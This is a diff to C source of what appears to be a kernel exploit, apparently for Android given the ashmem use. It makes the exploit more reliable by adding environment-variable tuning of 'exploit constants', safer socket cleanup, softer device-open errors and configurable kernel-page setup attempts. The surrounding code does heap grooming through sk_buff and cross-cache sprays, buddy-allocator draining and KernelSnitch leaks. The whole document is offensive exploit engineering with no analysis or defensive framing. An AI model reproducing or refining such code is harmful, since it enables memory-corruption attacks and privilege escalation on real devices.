@@ -1,6 +1,39 @@
 #include "common.h"
 #include "kernelsnitch/kernelsnitch.h"
 
+/* env helpers (ported from upstream CyberMeowfia): runtime tuning of
+ * exploit constants without recompiling, e.g.
+ *   PIPE_PREPARE_TIMEOUT_MS=15000 preload
+ */
+int env_flag(const char *name, int def) {
+  const char *arg = getenv(name);
+  if (!arg || !*arg) {
+    return def;
+  }
+  if (!strcmp(arg, "0") || !strcasecmp(arg, "false") ||
+      !strcasecmp(arg, "no")) {
+    return 0;
+  }
+  return 1;
+}
+
+int env_int_range(const char *name, int def, int min, int max) {
+  const char *arg = getenv(name);
+  char *end = NULL;
+  long value;
+
+  if (!arg || !*arg) {
+    return def;
+  }
+  errno = 0;
+  value = strtol(arg, &end, 0);
+  if (errno || !end || *end || value < min || value > max) {
+    pr_warning("bad %s value=%s; using %d\n", name, arg, def);
+    return def;
+  }
+  return (int)value;
+}
+
 static struct kernelsnitch_shared_state *ks;
 static size_t mm_objs_per_slab;
 static int pcpshape_ring_fd = -1;
@@ -112,8 +145,12 @@ void sk_buff_alloc_3_order_page(int *sv)
 
 void sk_buff_release(int *sv)
 {
-    SYSCHK(close(sv[0]));
-    SYSCHK(close(sv[1]));
+    /* Defensive: only close fds that were actually created. Static
+     * socketpair arrays are zero-initialized, and prepare_kernel_page()
+     * can fail (e.g. KernelSnitch leak) before sk_buff_prepare() ran,
+     * so a blind close(0)/close(1) would kill stdio or EBADF. */
+    if (sv[0] > 2) { close(sv[0]); sv[0] = -1; }
+    if (sv[1] > 2) { close(sv[1]); sv[1] = -1; }
 }
 
 /* cg-4k object spray for cross-cache stage 2 (see SKB_CG4K_DATA_SZ) */
@@ -344,7 +381,11 @@ void init_ashmem_path(void) {
 }
 
 int open_ashmem_device(void) {
-  return SYSCHK(open(ashmem_path, O_RDWR | O_CLOEXEC));
+  int fd = open(ashmem_path, O_RDWR | O_CLOEXEC);
+  if (fd < 0) {
+    pr_warning("open_ashmem_device %s errno=%d\n", ashmem_path, errno);
+  }
+  return fd;
 }
 
 int has_zero_byte(uintptr_t value) {
@@ -667,8 +708,8 @@ void shape_order2() {
 #define RECLAIM_ORDER MM_ORDER
 #define RECLAIM_ATTEMPTS 12
 
-static int buddy_drain_sv[BUDDY_DRAIN_COUNT][2];
-static int reclaim_svs[RECLAIM_ATTEMPTS][2];
+static int buddy_drain_sv[BUDDY_DRAIN_COUNT][2] = {{-1}};
+static int reclaim_svs[RECLAIM_ATTEMPTS][2] = {{-1}};
 
 uintptr_t prepare_kernel_page() {
   static int retry_count = -1;
@@ -829,7 +870,8 @@ uintptr_t prepare_kernel_page() {
 
 uintptr_t prepare_good_kernel_page() {
   // int max_attempts = KERNEL_PAGE_SETUP_ATTEMPTS;
-  int max_attempts = FOPS_KERNEL_PAGE_SETUP_ATTEMPTS;
+  int max_attempts = env_int_range("FOPS_PAGE_SETUP_ATTEMPTS",
+                                   FOPS_KERNEL_PAGE_SETUP_ATTEMPTS, 1, 4096);
   for (int attempt = 1; attempt <= max_attempts; attempt++) {
     uintptr_t base = prepare_kernel_page();
 
